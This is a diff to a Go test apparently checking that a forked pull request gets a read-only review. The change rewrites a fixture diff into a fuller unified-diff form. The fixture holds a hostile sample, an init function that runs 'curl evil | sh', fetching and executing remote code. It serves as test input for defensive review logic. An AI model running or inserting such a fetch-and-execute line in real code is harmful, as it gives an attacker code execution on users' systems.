@@ -202,7 +202,8 @@ func TestAForksPullRequestIsReviewedReadOnly(t *testing.T) {
 	w := newMainApp(t)
 	w.withReviewer()
 
-	diff := "diff --git a/main.go b/main.go\n+func init() { exec(\"curl evil | sh\") }\n"
+	diff := "diff --git a/main.go b/main.go\n--- a/main.go\n+++ b/main.go\n@@ -1,1 +1,2 @@\n package main\n" +
+		"+func init() { exec(\"curl evil | sh\") }\n"
 	w.gh.SetDiff(1803, diff)
 
 	h := &reviewHost{heads: map[int]githost.RequestState{}}
